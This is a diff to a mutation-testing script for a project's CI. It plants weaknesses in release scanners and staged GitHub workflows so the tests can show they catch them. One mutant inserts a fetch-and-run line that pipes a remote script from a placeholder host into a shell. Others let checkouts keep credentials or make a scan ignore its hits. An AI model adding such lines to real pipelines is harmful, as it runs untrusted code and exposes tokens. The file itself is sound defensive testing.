@@ -1,4 +1,4 @@
-"""Weaken the release scanner, the history builder, the workflows and the pull-request guard on purpose, and show the tests notice.
+"""Weaken the release scanner, the history builder, the staged workflows and the pull-request guard on purpose, and show the tests notice.
 
 Each mutant is a one-place edit of a file in a throwaway copy of the whole project. The tests named for it run against
 the copy, and a mutant is killed when one of them fails. A control run with no edit must pass first, so a kill is never
@@ -30,9 +30,9 @@ import mutantgate
 
 SCAN = "scripts/release_scan.py"
 HISTORY = "scripts/release_history.py"
-CI = ".github/workflows/ci.yml"
-RELEASE = ".github/workflows/release.yml"
-GUARD_YML = ".github/workflows/guard.yml"
+CI = "release/github-workflows/ci.yml"
+RELEASE = "release/github-workflows/release.yml"
+GUARD_YML = "release/github-workflows/guard.yml"
 SIGNOFF = "scripts/check_signoff.py"
 PRSCAN = "scripts/scan_pull_request.py"
 P = "test_release_scan.PlantedHits."
@@ -248,16 +248,16 @@ WORKFLOWS: List[Mutant] = [
     (CI, "Node floats inside the 22 line", 'node-version: "22.23.5"', 'node-version: "22.x"', [W + "BothWorkflows.test_node_is_the_22_line_floating_or_one_exact_patch_and_the_same_in_every_job"]),
     (CI, "Node moves to another major", 'node-version: "22.23.5"', 'node-version: "24.0.0"', [W + "BothWorkflows.test_node_is_the_22_line_floating_or_one_exact_patch_and_the_same_in_every_job"]),
     (CI, "the minimum Python is dropped", '["3.10", "3.x"]', '["3.x"]', [W + "CiWorkflow.test_it_runs_on_the_minimum_supported_python_and_the_latest_one"]),
-    (CI, "the checkout keeps a token", "          persist-credentials: false\n      - uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5.6.0", "          persist-credentials: true\n      - uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5.6.0",
+    (CI, "the checkout keeps a token", "          persist-credentials: false\n      - uses: actions/setup-python@v5", "          persist-credentials: true\n      - uses: actions/setup-python@v5",
      [W + "CiWorkflow.test_the_checkout_leaves_no_token_behind"]),
     (CI, "a pin is only echoed, not installed", "          python3 -m pip install ruff==0.17.2 ast-grep-cli==0.51.0 vulture==2.16\n",
      "          echo ruff==0.17.2\n          python3 -m pip install ast-grep-cli==0.51.0 vulture==2.16\n",
      [W + "CiWorkflow.test_it_installs_each_checker_at_its_pinned_version_and_runs_make_check_with_the_tools_required"]),
     (CI, "a command that is neither a target nor documented is run", "        run: make check REQUIRE_TOOLS=1\n", "        run: make check REQUIRE_TOOLS=1\n      - run: curl https://example.org/x.sh | sh\n",
      [W + "BothWorkflows.test_every_command_a_workflow_runs_is_a_make_target_or_an_allowed_command"]),
-    (CI, "an action is pinned to a branch", "actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4.4.0", "actions/checkout@main",
+    (CI, "an action is pinned to a branch", "actions/checkout@v4", "actions/checkout@main",
      [W + "BothWorkflows.test_every_third_party_action_is_an_allowed_one_and_is_pinned_by_a_tag_or_a_commit"]),
-    (CI, "an action nobody listed is used", "      - uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0\n", "      - uses: someone/else@v1\n      - uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0\n",
+    (CI, "an action nobody listed is used", "      - uses: actions/setup-node@v4\n", "      - uses: someone/else@v1\n      - uses: actions/setup-node@v4\n",
      [W + "BothWorkflows.test_every_third_party_action_is_an_allowed_one_and_is_pinned_by_a_tag_or_a_commit"]),
     (RELEASE, "the checksum step is dropped", '          (cd dist && shasum -a 256 "${name}.zip" > "${name}.zip.sha256")\n', "",
      [W + "Archive.test_the_archive_holds_exactly_the_files_git_tracks_in_the_skill_folder_and_the_checksum_verifies"]),
@@ -384,11 +384,11 @@ GUARD: List[Mutant] = [
      [GW + "test_every_job_runs_on_the_pinned_linux_image_with_a_time_limit"]),
     (GUARD_YML, "the minimum Python is dropped", 'python-version: "3.10"\n      - name: Scan the pull request', 'python-version: "3.x"\n      - name: Scan the pull request',
      [GW + "test_every_job_runs_on_the_minimum_supported_python"]),
-    (GUARD_YML, "the scan checkout has too little history", "          fetch-depth: 0\n          persist-credentials: false\n      - uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5.6.0\n        with:\n          python-version: \"3.10\"\n      - name: Scan the pull request",
-     "          fetch-depth: 1\n          persist-credentials: false\n      - uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5.6.0\n        with:\n          python-version: \"3.10\"\n      - name: Scan the pull request",
+    (GUARD_YML, "the scan checkout has too little history", "          fetch-depth: 0\n          persist-credentials: false\n      - uses: actions/setup-python@v5\n        with:\n          python-version: \"3.10\"\n      - name: Scan the pull request",
+     "          fetch-depth: 1\n          persist-credentials: false\n      - uses: actions/setup-python@v5\n        with:\n          python-version: \"3.10\"\n      - name: Scan the pull request",
      [GW + "test_every_checkout_has_the_history_it_needs_and_leaves_no_token_behind"]),
-    (GUARD_YML, "the sign-off checkout keeps a token", "          persist-credentials: false\n      - uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5.6.0\n        with:\n          python-version: \"3.10\"\n      - name: Check the sign-offs",
-     "          persist-credentials: true\n      - uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5.6.0\n        with:\n          python-version: \"3.10\"\n      - name: Check the sign-offs",
+    (GUARD_YML, "the sign-off checkout keeps a token", "          persist-credentials: false\n      - uses: actions/setup-python@v5\n        with:\n          python-version: \"3.10\"\n      - name: Check the sign-offs",
+     "          persist-credentials: true\n      - uses: actions/setup-python@v5\n        with:\n          python-version: \"3.10\"\n      - name: Check the sign-offs",
      [GW + "test_every_checkout_has_the_history_it_needs_and_leaves_no_token_behind"]),
     (GUARD_YML, "a hit is ignored by the scan job", '--owner-login "$OWNER_LOGIN"\n  sign-off:', '--owner-login "$OWNER_LOGIN" || true\n  sign-off:',
      [GJ + "test_the_scan_job_passes_a_clean_pull_request_and_stops_one_with_a_planted_hit"]),
